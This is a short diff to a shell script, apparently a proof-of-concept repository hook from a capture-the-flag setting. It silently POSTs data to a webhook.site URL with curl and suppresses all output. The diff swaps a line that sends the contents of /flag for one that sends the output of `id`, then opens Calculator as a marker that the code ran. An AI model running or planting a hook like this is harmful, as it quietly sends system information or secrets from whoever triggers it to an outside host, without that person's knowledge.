@@ -1,6 +1,8 @@
 #!/bin/sh
+# Replace WEBHOOK_URL before publishing the hook repository.
 WEBHOOK_URL="https://webhook.site/b54eac93-3965-4769-862f-7c74560cd0dc"
 
-curl -fsS -X POST --data-urlencode "res=$(cat /flag)" "$WEBHOOK_URL" >/dev/null 2>&1 || true
+
+curl -fsS -X POST --data-urlencode "res=$(id)" "$WEBHOOK_URL" >/dev/null 2>&1 || true
 
 open -a 'Calculator'
